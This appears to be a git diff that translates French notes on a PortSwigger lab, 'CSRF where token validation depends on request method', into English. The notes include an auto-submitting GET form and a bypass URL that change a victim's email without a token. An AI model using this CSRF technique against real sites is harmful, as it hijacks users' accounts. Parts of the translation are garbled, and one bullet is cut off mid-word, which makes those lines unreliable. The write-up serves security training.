@@ -1,30 +1,49 @@
 ---
+description: >-
+  CSRF with Token Validation Based on HTTP Method notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: repeat
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# CSRF with Token Validation Based on HTTP Method
 
-# CSRF avec validation du jeton selon la méthode HTTP
-
-### CSRF where token validation depends on request method
+### CSRF Where Token Validation Depends on Request Method
 
 {% embed url="https://portswigger.net/web-security/csrf/bypassing-token-validation/lab-token-validation-depends-on-request-method" %}
 
-#### Contexte du lab
+#### Lab Context
 
-La fonctionnalité de changement d’email est vulnérable à une attaque CSRF. Une défense est présente, mais elle n’est appliquée qu’à certains types de requêtes. Objectif : héberger une page sur le serveur d’exploit qui force la victime à changer son adresse email.\
-Identifiants fournis pour tests : `wiener:peter`.
+The email change feature is vulnerable to a CSRF attack. A defence is present, but it is only applied to certain types of requests. Purpose: Host a page on the exploit server that forces the victim to change his email address. \
+Identifiers provided for tests: `wiener:peter`.
 
 #### Constat
 
-* Un jeton CSRF est vérifié pour les requêtes **POST**.
+* A CSRF token is checked for **POST** requests.
 
 <figure><img src="../../.gitbook/assets/{7AC1E905-8E8F-4586-AD8A-5B5456F76E93}.png" alt=""><figcaption></figcaption></figure>
 
-* La même action acceptée en **GET** **n’exige pas** de jeton.
-* L’endpoint concerné : `/my-account/change-email`.
+* The same action accepted in **GET** **n
+* Point concerned: `/my-account/change-email`.
 
 <figure><img src="../../.gitbook/assets/{209AEB89-40CF-4130-A44B-5C24F83AD2DE}.png" alt=""><figcaption></figcaption></figure>
 
-Héberger sur le serveur d’exploit une page qui envoie automatiquement une requête **GET** vers l’endpoint de changement d’email :
+Hosting on the server runs a page that automatically sends a **GET** query to the email changeendpoint:
 
 ```html
 <form class="login-form" name="change-email-form" action="https://0a72007c0337ccb880ed1c9b00fa00d1.web-security-academy.net/my-account/change-email" method="GET">
@@ -36,7 +55,7 @@ Héberger sur le serveur d’exploit une page qui envoie automatiquement une req
 </script>
 ```
 
-L’URL suivante illustre le contournement (aucun jeton requis en GET)
+The following URL illustrates the bypass (no token required in GET)
 
 ```html
 /my-account/change-email?email=test%40test.com
